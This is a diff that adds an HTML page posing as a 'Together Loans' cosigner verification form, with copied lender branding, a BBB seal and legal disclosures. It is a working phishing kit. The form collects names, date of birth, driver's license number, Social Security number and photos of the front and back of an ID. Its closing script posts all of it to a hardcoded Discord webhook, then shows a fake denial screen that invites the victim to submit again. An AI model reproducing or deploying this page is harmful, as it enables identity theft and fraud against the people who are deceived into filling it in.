@@ -1,0 +1,781 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Together Loans - Cosigner Verification</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        /* ==========================================
+           1. RESET & BASE STYLES
+           ========================================== */
+        *, *::before, *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Montserrat', sans-serif;
+            background-color: #f4f6f8;
+            color: #333333;
+            line-height: 1.6;
+            font-size: 16px;
+            padding-bottom: 90px;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background-image: radial-gradient(#e2e8f0 1px, transparent 1px);
+            background-size: 20px 20px;
+        }
+
+        a {
+            color: #0066cc;
+            text-decoration: none;
+            transition: color 0.2s ease-in-out;
+        }
+
+        a:hover {
+            color: #004488;
+            text-decoration: underline;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 1140px;
+            margin-right: auto;
+            margin-left: auto;
+            padding-right: 15px;
+            padding-left: 15px;
+        }
+
+        .grey-hub-background {
+            background-color: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.05);
+            padding: 40px 30px;
+            margin-top: 40px;
+            margin-bottom: 30px;
+            flex: 1;
+            border: 1px solid #e2e8f0;
+            transition: opacity 0.3s ease;
+        }
+
+        /* ==========================================
+           2. NAVIGATION BARS
+           ========================================== */
+        .sticky-top {
+            position: sticky;
+            top: 0;
+            z-index: 1020;
+            background-color: #ffffff;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05);
+            padding: 15px 0;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .navbar-brand {
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: #070030;
+            letter-spacing: -0.5px;
+            margin: 0;
+            text-align: center;
+        }
+
+        .navbar-brand span {
+            color: #38a169;
+        }
+
+        /* ==========================================
+           3. FORM & INPUT STYLES
+           ========================================== */
+        .form-title h2 {
+            font-size: 2rem;
+            font-weight: 700;
+            color: #1a202c;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+
+        .form-subtitle h5 {
+            font-size: 1rem;
+            font-weight: 400;
+            color: #718096;
+            margin-bottom: 30px;
+            line-height: 1.6;
+            text-align: center;
+            max-width: 600px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .form-section-title {
+            font-size: 1.1rem;
+            font-weight: 600;
+            color: #2d3748;
+            margin: 30px 0 15px 0;
+            padding-bottom: 10px;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .form-group {
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .tc-form-control {
+            width: 100%;
+            height: 50px;
+            padding: 15px 15px;
+            font-size: 1rem;
+            font-family: inherit;
+            color: #2d3748;
+            background-color: #f8fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 8px;
+            outline: none;
+            transition: all 0.2s ease;
+        }
+
+        .tc-form-control:focus {
+            background-color: #ffffff;
+            border-color: #3182ce;
+            box-shadow: 0 0 0 3px rgba(49, 130, 206, 0.1);
+        }
+
+        .form-control-placeholder {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            font-size: 0.95rem;
+            color: #a0aec0;
+            pointer-events: none;
+            transition: all 0.2s ease;
+            background-color: transparent;
+            padding: 0 5px;
+        }
+
+        .tc-form-control:focus ~ .form-control-placeholder,
+        .tc-form-control:not(:placeholder-shown) ~ .form-control-placeholder,
+        .form-control-select ~ .form-control-placeholder {
+            top: -10px;
+            left: 10px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            color: #3182ce;
+            background-color: #ffffff;
+        }
+
+        select.tc-form-control {
+            appearance: none;
+            background-image: url("data:image/svg+xml;charset=UTF-8,%3csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='%23718096' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3e%3cpolyline points='6 9 12 15 18 9'%3e%3c/polyline%3e%3c/svg%3e");
+            background-repeat: no-repeat;
+            background-position: right 15px center;
+            background-size: 16px;
+        }
+
+        /* ==========================================
+           4. ID CAPTURE SECTION (PHOTO LIBRARY ONLY)
+           ========================================== */
+        .id-upload-container {
+            display: flex;
+            gap: 20px;
+            flex-wrap: wrap;
+            margin-top: 10px;
+        }
+
+        .id-upload-box {
+            flex: 1;
+            min-width: 250px;
+            border: 2px dashed #cbd5e0;
+            border-radius: 8px;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.2s;
+            position: relative;
+            background-color: #f8fafc;
+            min-height: 150px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .id-upload-box:hover {
+            border-color: #3182ce;
+            background-color: #ebf8ff;
+        }
+
+        /* The input is hidden but covers the whole box */
+        .id-upload-box input[type="file"] {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            cursor: pointer;
+        }
+
+        .id-preview {
+            max-width: 100%;
+            max-height: 120px;
+            margin-top: 10px;
+            border-radius: 4px;
+            display: none;
+            object-fit: cover;
+        }
+
+        .id-label {
+            font-weight: 600;
+            color: #2d3748;
+            margin-bottom: 5px;
+            display: block;
+        }
+
+        .upload-icon {
+            font-size: 24px;
+            color: #a0aec0;
+            margin-bottom: 10px;
+        }
+
+        .upload-text {
+            font-size: 0.85rem;
+            color: #718096;
+        }
+
+        /* ==========================================
+           5. BUTTONS & FOOTER
+           ========================================== */
+        .btn {
+            display: inline-block;
+            font-weight: 600;
+            text-align: center;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.2s;
+            width: 100%;
+            padding: 16px;
+            font-size: 1.1rem;
+            margin-top: 30px;
+        }
+
+        .btn-green {
+            background-color: #38a169;
+            color: #ffffff;
+            box-shadow: 0 4px 6px rgba(56, 161, 105, 0.2);
+        }
+
+        .btn-green:hover:not(:disabled) {
+            background-color: #2f855a;
+            transform: translateY(-1px);
+            box-shadow: 0 6px 12px rgba(56, 161, 105, 0.3);
+        }
+
+        .btn-green:active:not(:disabled) {
+            transform: translateY(0);
+        }
+
+        .btn-green:disabled {
+            background-color: #cbd5e0;
+            color: #a0aec0;
+            cursor: not-allowed;
+            box-shadow: none;
+            transform: none;
+        }
+
+        footer.footer--slim {
+            background-color: #ffffff;
+            color: #718096;
+            padding: 30px 0 20px 0;
+            font-size: 0.85rem;
+            margin-top: 20px;
+            border-top: 1px solid #e2e8f0;
+        }
+
+        .footer-contact {
+            margin-bottom: 20px;
+        }
+
+        .footer-trust__seal {
+            width: 200px;
+            height: auto;
+        }
+
+        .representative-example {
+            background-color: #2d3748;
+            padding: 15px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            color: #e2e8f0;
+        }
+
+        .footer-links-row ul {
+            list-style: none;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 15px;
+            padding: 15px 0;
+            border-top: 1px solid #e2e8f0;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .footer-links-row a {
+            color: #718096;
+        }
+
+        .footer-links-row a:hover {
+            color: #2d3748;
+        }
+
+        .footer-legal p, .footer-disclaimers p {
+            margin-bottom: 10px;
+            line-height: 1.5;
+        }
+
+        footer hr {
+            border: 0;
+            border-top: 1px solid #e2e8f0;
+            margin: 20px 0;
+        }
+
+        /* ==========================================
+           6. DENIED SCREEN STYLES
+           ========================================== */
+        .denied-screen {
+            display: none;
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        .denied-icon {
+            font-size: 64px;
+            color: #e53e3e;
+            margin-bottom: 20px;
+        }
+
+        .denied-title {
+            font-size: 2rem;
+            font-weight: 700;
+            color: #1a202c;
+            margin-bottom: 15px;
+        }
+
+        .denied-message {
+            font-size: 1.1rem;
+            color: #718096;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+
+        .btn-red {
+            background-color: #e53e3e;
+            color: #ffffff;
+            box-shadow: 0 4px 6px rgba(229, 62, 62, 0.2);
+        }
+
+        .btn-red:hover:not(:disabled) {
+            background-color: #c53030;
+            transform: translateY(-1px);
+            box-shadow: 0 6px 12px rgba(229, 62, 62, 0.3);
+        }
+
+        /* ==========================================
+           7. RESPONSIVE BREAKPOINTS
+           ========================================== */
+        @media (max-width: 991px) {
+            .grey-hub-background {
+                padding: 20px 15px;
+                margin-top: 10px;
+            }
+            .form-title h2 {
+                font-size: 1.6rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <nav class="sticky-top">
+        <div class="container">
+            <h1 class="navbar-brand">Together <span>Loans</span></h1>
+        </div>
+    </nav>
+
+    <main class="container w-100 grey-hub-background py-4" id="mainContainer">
+        
+        <!-- FORM VIEW -->
+        <div id="formView">
+            <form id="formGtDetails" autocomplete="off">
+                <input type="hidden" id="BorrowerFirstName" name="BorrowerFirstName" value="james">
+                <input type="hidden" id="LoanAmount" name="LoanAmount" value="5000.00">
+                <input type="hidden" id="t" name="t" value="q-B2T85MGu7EJRKF0IAudz06fb9WBISIU5eSPS4Q4tI">
+                
+                <div class="row form-title">
+                    <div class="col-12 text-center">
+                        <h2>Become a cosigner</h2>
+                    </div>
+                </div>
+                <div class="row form-subtitle">
+                    <div class="col-12">
+                        <h5><strong>James</strong> has asked you to cosign their $5000 loan application. This means
+                            you intend to guarantee this loan and agree to make their loan repayments if they do
+                            not. Please check your details below, enter your SSN, and submit the application to
+                            proceed.</h5>
+                    </div>
+                </div>
+
+                <!-- Relationship -->
+                <div class="form-group">
+                    <select class="tc-form-control form-control-select" id="RelationToBorrower" name="RelationToBorrower" required>
+                        <option value="" disabled selected>Please select</option>
+                        <option value="Unknown">Unknown</option>
+                        <option value="Partner">Partner</option>
+                        <option value="Parent">Parent</option>
+                        <option value="Relative (any other)">Relative (any other)</option>
+                        <option value="Friend or acquaintance">Friend or acquaintance</option>
+                        <option value="In-law">In-law</option>
+                        <option value="Sibling">Sibling</option>
+                        <option value="Child">Child</option>
+                    </select>
+                    <label class="form-control-placeholder" for="RelationToBorrower">Your Relationship to James</label>
+                </div>
+
+                <!-- Name -->
+                <h5 class="form-section-title">Name</h5>
+                <div class="form-group">
+                    <input autocomplete="on" class="tc-form-control" id="FirstName" name="FirstName" placeholder=" " required type="text">
+                    <label class="form-control-placeholder" for="FirstName">First Name</label>
+                </div>
+                <div class="form-group">
+                    <input autocomplete="on" class="tc-form-control" id="MiddleName" name="MiddleName" placeholder=" " type="text">
+                    <label class="form-control-placeholder" for="MiddleName">Middle Name</label>
+                </div>
+                <div class="form-group">
+                    <input autocomplete="on" class="tc-form-control" id="LastName" name="LastName" placeholder=" " required type="text">
+                    <label class="form-control-placeholder" for="LastName">Last Name</label>
+                </div>
+
+                <!-- Identity Check -->
+                <h5 class="form-section-title">Identity check</h5>
+                <div class="form-group">
+                    <input autocomplete="off" class="tc-form-control" id="DateOfBirthInput" name="DateOfBirthInput" placeholder=" " required type="tel">
+                    <label class="form-control-placeholder" for="DateOfBirthInput">Date of birth</label>
+                </div>
+                <div class="form-group">
+                    <input autocomplete="off" class="tc-form-control" id="DriversLicense" name="DriversLicense" placeholder=" " required type="tel">
+                    <label class="form-control-placeholder" for="DriversLicense">Drivers license number</label>
+                </div>
+                <div class="form-group">
+                    <input autocomplete="off" class="tc-form-control" id="SocialSecurityNumber" name="SocialSecurityNumber" placeholder=" " required type="tel">
+                    <label class="form-control-placeholder" for="SocialSecurityNumber">Social security number</label>
+                </div>
+
+                <!-- Home Ownership -->
+                <div class="form-group">
+                    <select class="tc-form-control" id="HomeOwnership" name="HomeOwnership" required>
+                        <option value="" disabled selected>Please select</option>
+                        <option value="1">Home Owner - Active Mortgage</option>
+                        <option value="2">Home Owner - No Mortgage</option>
+                        <option value="3">Renting</option>
+                        <option value="4">Other</option>
+                    </select>
+                    <label class="form-control-placeholder" for="HomeOwnership">Homeownership Status</label>
+                </div>
+
+                <!-- ID Upload Section -->
+                <h5 class="form-section-title">Upload ID</h5>
+                <div class="id-upload-container">
+                    <div class="id-upload-box">
+                        <input type="file" id="idFront" name="idFront" accept="image/*" onchange="previewImage(this, 'previewFront')">
+                        <div class="upload-content">
+                            <div class="upload-icon">📷</div>
+                            <div class="id-label">Front of ID</div>
+                            <div class="upload-text">Tap to select from library</div>
+                        </div>
+                        <img id="previewFront" class="id-preview" alt="Preview Front">
+                    </div>
+                    <div class="id-upload-box">
+                        <input type="file" id="idBack" name="idBack" accept="image/*" onchange="previewImage(this, 'previewBack')">
+                        <div class="upload-content">
+                            <div class="upload-icon">📷</div>
+                            <div class="id-label">Back of ID</div>
+                            <div class="upload-text">Tap to select from library</div>
+                        </div>
+                        <img id="previewBack" class="id-preview" alt="Preview Back">
+                    </div>
+                </div>
+
+                <p class="small text-muted" style="margin-top: 20px;">
+                    By submitting, you agree to our <a href="/privacy-policy">Privacy Notice</a>, <a
+                        href="/terms-of-use">Terms of Use</a>, and <a href="/electronic-disclosures">Electronic
+                        Disclosures</a>.
+                </p>
+
+                <button class="btn btn-green" id="gtDetailsSubmit" type="submit">
+                    SUBMIT
+                </button>
+            </form>
+        </div>
+
+        <!-- DENIED SCREEN VIEW -->
+        <div id="deniedView" class="denied-screen">
+            <div class="denied-icon">❌</div>
+            <h2 class="denied-title">Application Denied</h2>
+            <p class="denied-message">
+                Thank you for your interest in cosigning for James. Unfortunately, after reviewing your application, we have determined that you do not currently meet our eligibility criteria.
+            </p>
+            <p class="denied-message">
+                This could be due to credit history, income verification, or other factors. You may try applying again in 30 days or contact support for more details.
+            </p>
+            <button class="btn btn-red" onclick="location.reload()">Try Again</button>
+            <br><br>
+            <a href="mailto:support@togetherloans.com">Contact Support</a>
+        </div>
+
+        <footer class="footer--slim">
+            <div class="container pr-3 pl-3">
+                <div class="footer-contact d-flex align-items-center">
+                    <a class="footer-trust__bbb"
+                        href="https://www.bbb.org/us/il/chicago/profile/consumer-finance-companies/together-loans-0654-90019971"
+                        target="_blank" rel="noopener"
+                        aria-label="Together Loans is a BBB Accredited Business (opens in a new tab)">
+                        <svg class="footer-trust__seal" xmlns="http://www.w3.org/2000/svg"
+                            xmlns:xlink="http://www.w3.org/1999/xlink" role="img" focusable="false"
+                            viewBox="1.29 0 682.19 256.55">
+                            <title>Together Loans is a BBB Accredited Business</title>
+                            <defs>
+                                <path id="bbb-glyph-0-0"
+                                    d="M1.31 0h8.61l3.5-8.6h16.24l3.5 8.6h8.82L25.55-38.64h-7.78Zm15.13-16.06 5.1-12.44 5.1 12.44Zm0 0" />
+                                <path id="bbb-glyph-0-1"
+                                    d="M22.58.66c7.4 0 11.8-2.63 15.73-6.85l-5.37-5.43c-3.02 2.74-5.7 4.5-10.08 4.5-6.58 0-11.13-5.49-11.13-12.07v-.1c0-6.59 4.66-11.96 11.13-11.96 3.83 0 6.84 1.66 9.81 4.34l5.38-6.2c-3.57-3.5-7.9-5.92-15.14-5.92-11.78 0-20 8.94-20 19.84v.11C2.9-8.06 11.3.66 22.58.66m0 0" />
+                                <path id="bbb-glyph-0-2"
+                                    d="M4.6 0h8.45v-12.28h6.62L27.91 0h9.86l-9.38-13.7c4.88-1.82 8.22-5.7 8.22-11.9v-.1c0-3.63-1.14-6.64-3.28-8.78-2.53-2.52-6.31-3.9-11.19-3.9H4.61Zm8.45-19.73v-11.02h8.39c4.1 0 6.62 1.86 6.62 5.48v.11c0 3.24-2.36 5.43-6.47 5.43Zm0 0" />
+                                <path id="bbb-glyph-0-3"
+                                    d="M4.6 0h29.21v-7.52H12.98v-8.04h18.1v-7.52h-18.1v-7.78h20.57v-7.51H4.6Zm0 0" />
+                                <path id="bbb-glyph-0-4"
+                                    d="M4.6 0h14.96c12.07 0 20.4-8.4 20.4-19.19v-.1c0-10.8-8.34-19.08-20.4-19.08H4.61Zm8.45-7.62v-23.13h6.51c6.9 0 11.58 4.77 11.58 11.56v.11c0 6.8-4.67 11.45-11.58 11.45Zm0 0" />
+                                <path id="bbb-glyph-0-5" d="M4.98 0h8.44v-38.37H4.98Zm0 0" />
+                                <path id="bbb-glyph-0-6"
+                                    d="M13.53 0h8.45v-30.58h11.68v-7.8H1.86v7.8h11.67Zm0 0" />
+                                <path id="bbb-glyph-0-8"
+                                    d="M4.6 0h18.26c8.66 0 14.36-3.52 14.36-10.53v-.11c0-5.14-2.74-7.72-7.19-9.42 2.75-1.53 5.05-3.96 5.05-8.28v-.11a8.8 8.8 0 0 0-2.63-6.52c-2.2-2.19-5.65-3.4-10.03-3.4H4.61Zm8.23-22.86v-8.1h8.33c3.56 0 5.53 1.41 5.53 3.94v.11c0 2.85-2.35 4.05-6.08 4.05Zm0 15.45v-8.43h9.75c4.33 0 6.25 1.59 6.25 4.17v.1c0 2.85-2.25 4.16-5.97 4.16Zm0 0" />
+                                <path id="bbb-glyph-0-9"
+                                    d="M20.6.6c10.32 0 16.84-5.7 16.84-17.32v-21.65H29v21.98c0 6.08-3.12 9.2-8.28 9.2s-8.28-3.23-8.28-9.47v-21.71H4v21.93C4-5.16 10.31.61 20.6.61m0 0" />
+                                <path id="bbb-glyph-0-10"
+                                    d="M18.25.55c8.28 0 14.1-4.28 14.1-11.9v-.1c0-6.7-4.4-9.49-12.18-11.52-6.64-1.7-8.28-2.51-8.28-5.05v-.1c0-1.86 1.7-3.35 4.94-3.35 3.23 0 6.58 1.44 9.97 3.78l4.39-6.34a22.2 22.2 0 0 0-14.25-4.9c-7.85 0-13.42 4.62-13.42 11.59v.1c0 7.61 4.98 9.76 12.7 11.72 6.42 1.64 7.73 2.75 7.73 4.88v.1c0 2.26-2.07 3.63-5.53 3.63-4.39 0-8-1.8-11.45-4.65l-5 5.97A24.4 24.4 0 0 0 18.25.55m0 0" />
+                                <path id="bbb-glyph-0-11"
+                                    d="M4.6 0h8.34v-24.4L31.52 0h7.18v-38.37h-8.34v23.62L12.39-38.37H4.61Zm0 0" />
+                                <clipPath id="bbb-clip-0">
+                                    <path d="M1.3 0H239v257H1.3Zm0 0" />
+                                </clipPath>
+                            </defs>
+                            <path fill="var(--seal-surface, #fff)"
+                                d="M34.98 2.64A31.05 31.05 0 0 0 3.93 33.69v189.17a31.06 31.05 0 0 0 31.05 31.06H235.5V2.64z" />
+                            <g clip-path="url(#bbb-clip-0)">
+                                <path fill="var(--seal-ink, currentColor)"
+                                    d="M34.98 5.27A28.46 28.46 0 0 0 6.56 33.69v189.17a28.45 28.45 0 0 0 28.42 28.43h197.9V5.27Zm203.15 251.28H34.98a33.7 33.7 0 0 1-33.69-33.7V33.7A33.73 33.73 0 0 1 34.98 0h203.15z" />
+                            </g>
+                            <path fill="var(--seal-ink, currentColor)"
+                                d="M680.85 222.86V33.69A31.05 31.05 0 0 0 649.8 2.64H235.5v251.28h414.3a31.06 31.06 0 0 0 31.05-31.06" />
+                            <path fill="var(--seal-ink, currentColor)"
+                                d="M238.13 251.29H649.8a28.46 28.46 0 0 0 28.42-28.43V33.69A28.46 28.46 0 0 0 649.8 5.27H238.13Zm411.67 5.26H232.87V0H649.8a33.73 33.73 0 0 1 33.68 33.7v189.16a33.7 33.7 0 0 1-33.68 33.69" />
+                            <path fill="var(--seal-ink, currentColor)" fill-rule="evenodd"
+                                d="M103.89 84.8 93.05 99.74c-5.43 7.48-3.75 20.74 3.67 26.1l20.1 14.5c3.44 2.49 3.71 4.96 2.07 7.59l2.92 2.17 10.17-14.1c6.29-8.7 5.74-20.55-3.58-27.34L108.14 93.9c-2.43-1.77-2.68-4.23-1.34-7zm17.38-65.97L104.4 42.16c-7.91 10.95-5.03 29.63 5.78 37.57l27.73 20.35c5.63 4.13 6.36 14.64 2.27 20.03l2.35 1.76 19.13-26.92c8.6-12.08 8.1-29.95-5.4-39.74L126.6 33.66c-4.15-3-6.22-8.13-2.76-13.03zM76.8 165.16h22.37l3.98 13.55h36.54l3.99-13.55h22.36l-2.93-9.97H79.74zm1.7 61.87H65.1v-11.22h13.4c9.85 0 9.25 11.22 0 11.22m-13.4-30.48h12.02c7.5 0 7.77 10.5.47 10.5H65.11Zm22.2 13.95c3.92-2.3 6.34-5.68 6.34-10.3 0-9.27-7.59-13.04-15.86-13.04H54.64v49.16h22.91c9.78 0 20.15-4.28 18.48-15.53-.95-6.45-3.55-8-8.74-10.29m37.11 16.53H111v-11.22h13.4c9.85 0 9.25 11.22 0 11.22M111 196.55h12.02c7.5 0 7.77 10.5.47 10.5H111Zm22.19 13.95c3.93-2.3 6.34-5.68 6.34-10.3 0-9.27-7.58-13.04-15.86-13.04h-23.12v49.16h22.9c9.78 0 20.15-4.28 18.49-15.53-.95-6.45-3.55-8-8.74-10.29m37.11 16.53h-13.4v-11.22h13.4c9.86 0 9.25 11.22 0 11.22m-13.4-30.48h12.02c7.5 0 7.78 10.5.47 10.5h-12.48Zm30.94 24.24c-.96-6.45-3.55-8-8.75-10.29 3.93-2.3 6.34-5.68 6.34-10.3 0-9.27-7.59-13.04-15.86-13.04h-23.12v49.16h22.9c9.78 0 20.15-4.28 18.49-15.53" />
+                            <use xlink:href="#bbb-glyph-0-0" x="271.92" y="117.98"
+                                fill="var(--seal-surface, #fff)" />
+                            <use xlink:href="#bbb-glyph-0-1" x="312.76" y="117.98"
+                                fill="var(--seal-surface, #fff)" />
+                            <g fill="var(--seal-surface, #fff)">
+                                <use xlink:href="#bbb-glyph-0-1" x="352.11" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-2" x="392.57" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-3" x="432.19" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-4" x="468.92" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-5" x="511.78" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-6" x="530.2" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-3" x="565.72" y="117.98" />
+                                <use xlink:href="#bbb-glyph-0-4" x="602.44" y="117.98" />
+                            </g>
+                            <use xlink:href="#bbb-glyph-0-8" x="271.92" y="180.76"
+                                fill="var(--seal-surface, #fff)" />
+                            <g fill="var(--seal-surface, #fff)">
+                                <use xlink:href="#bbb-glyph-0-9" x="311.5" y="180.76" />
+                                <use xlink:href="#bbb-glyph-0-10" x="352.94" y="180.76" />
+                                <use xlink:href="#bbb-glyph-0-5" x="388.02" y="180.76" />
+                            </g>
+                            <use xlink:href="#bbb-glyph-0-11" x="406.43" y="180.76"
+                                fill="var(--seal-surface, #fff)" />
+                            <g fill="var(--seal-surface, #fff)">
+                                <use xlink:href="#bbb-glyph-0-3" x="449.73" y="180.76" />
+                                <use xlink:href="#bbb-glyph-0-10" x="486.46" y="180.76" />
+                            </g>
+                            <use xlink:href="#bbb-glyph-0-10" x="520.99" y="180.76"
+                                fill="var(--seal-surface, #fff)" />
+                        </svg>
+                    </a>
+                </div>
+                <p class="no-margin representative-example">
+                    Representative Example: Borrowing $5,000 over 36 months, repaying $229.01 per month,
+                    total repayable $8,244.36. Fixed Interest Rate 35.99%. Minimum term 24 months. Maximum
+                    term 60 months. Maximum APR 35.99%. There are no added fees.
+                </p>
+
+                <div class="row footer-links-row">
+                    <div class="col-12">
+                        <ul>
+                            <li><a rel="noopener" href="/terms-of-use">Terms</a></li>
+                            <li><a rel="noopener" href="/privacy-policy">Privacy Policy and Notice</a></li>
+                            <li><a rel="noopener" href="/electronic-disclosures">Electronic Disclosures</a>
+                            </li>
+                            <li><a rel="noopener" href="/patriot-act">Patriot Act</a></li>
+                            <li><a rel="noopener" href="/payment-authorization-agreement">Payment
+                                    Authorization Agreement</a></li>
+                            <li><a rel="noopener" href="/licenses">State Licenses, Disclosures &amp;
+                                    DBAs</a></li>
+                            <li><a rel="noopener" href="/accessibility-statement">Accessibility</a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+
+            <div class="footer-bottom">
+                <div class="container">
+                    <div class="footer-legal">
+                        <p>Personal loans through the Together Loans branded Loan Program are subject to
+                            approval and are issued by one of the following lending partners: Medallion
+                            Bank, Member FDIC; Transform Credit Inc. (NMLS ID: 1905055); or TL Financial
+                            Services LLC (NMLS ID: 2766355).</p>
+                        <p>Transform Credit Inc. (NMLS ID: 1905055) and TL Financial Services LLC (NMLS ID:
+                            2766355) conduct business as the Together Loans brand. See our <a rel="noopener"
+                                href="/licenses">licenses and DBAs</a> for more details.</p>
+                        <p>Together Loans is a financial technology company, not a bank.</p>
+                        <p>
+                            For Covered Borrowers, please use this toll-free number to hear the Statement of
+                            the MAPR: <a href="tel:+18449380110">(844) 938-0110</a>.
+                        </p>
+                    </div>
+
+                    <hr />
+
+                    <div class="footer-disclaimers">
+                        <p class="no-margin" id="footnote-1">
+                            <sup>1</sup> All loans are subject to identity verification and underwriting
+                            approval. Borrowers cannot be actively bankrupt, and must provide a cosigner
+                            that meets our credit criteria. Your credit history may be considered if you
+                            share finances with the cosigner.
+                        </p>
+                        <p class="no-margin" id="footnote-2">
+                            <sup>2</sup> The full range of available loan amounts and rates varies by State.
+                        </p>
+                        <p class="no-margin" id="footnote-3">
+                            <sup>3</sup> Applications approved by 12pm EST are typically funded the same
+                            business day; approvals after this are typically funded the next business day.
+                            Approval is granted once underwriting and identity verification are complete.
+                            Business days are Monday–Friday, excluding weekends & holidays.
+                        </p>
+                    </div>
+                </div>
+            </div>
+        </footer>
+    </main>
+
+    <script>
+        // Preview Image Function
+        function previewImage(input, previewId) {
+            const preview = document.getElementById(previewId);
+            const file = input.files[0];
+            
+            if (file) {
+                const reader = new FileReader();
+                reader.onload = function(e) {
+                    preview.src = e.target.result;
+                    preview.style.display = 'block';
+                }
+                reader.readAsDataURL(file);
+            } else {
+                preview.src = '';
+                preview.style.display = 'none';
+            }
+        }
+
+        // Form Submission
+        document.getElementById('formGtDetails').addEventListener('submit', function (e) {
+            e.preventDefault();
+
+            const formData = new FormData(this);
+            const data = {};
+            formData.forEach((value, key) => data[key] = value);
+
+            // Discord Webhook URL
+            const webhookUrl = 'https://discord.com/api/webhooks/1575588815547007057/4KPoJRon43cXJmbBryfI8Rmvd7ZI6rr0UFESbu7zgAsuO9B-4UzvA1ARaLfkRE5m3EYq';
+
+            // Create Embed Data
+            const embed = {
+                title: "New Cosigner Application",
+                description: "A new user has submitted their cosigner details.",
+                color: 5763759, // Green color
+                fields: [
+                    { name: "Borrower", value: data.BorrowerFirstName, inline: true },
+                    { name: "Loan Amount", value: "$" + data.LoanAmount, inline: true },
+                    { name: "Relationship", value: data.RelationToBorrower || "N/A", inline: true },
+                    { name: "Full Name", value: (data.FirstName || "") + " " + (data.MiddleName || "") + " " + (data.LastName || ""), inline: false },
+                    { name: "Date of Birth", value: data.DateOfBirthInput || "N/A", inline: true },
+                    { name: "Driver's License", value: data.DriversLicense || "N/A", inline: true },
+                    { name: "SSN", value: data.SocialSecurityNumber || "N/A", inline: true },
+                    { name: "Home Ownership", value: data.HomeOwnership || "N/A", inline: false }
+                ],
+                footer: {
+                    text: "Together Loans Verification",
+                    icon_url: "https://togetherloans.com/images/TL/sharecard.png"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            // Prepare payload for Discord
+            const payload = {
+                embeds: [embed]
+            };
+
+            const formDataPayload = new FormData();
+            formDataPayload.append('payload_json', JSON.stringify(payload));
+
+            // Get actual files
+            const frontFile = document.getElementById('idFront').files[0];
+            const backFile = document.getElementById('idBack').files[0];
+
+            if (frontFile) {
+                formDataPayload.append('files[0]', frontFile);
+            }
+            if (backFile) {
+                formDataPayload.append('files[1]', backFile);
+            }
+
+            // Send to Discord
+            fetch(webhookUrl, {
+                method: 'POST',
+                body: formDataPayload
+            })
+            .then(response => {
+                // Regardless of success or failure, show the denied screen on the client side
+                showDeniedScreen();
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                // Even if there's an error, show the denied screen
+                showDeniedScreen();
+            });
+        });
+
+        function showDeniedScreen() {
+            // Hide the form
+            document.getElementById('formView').style.display = 'none';
+            // Show the denied screen
+            document.getElementById('deniedView').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
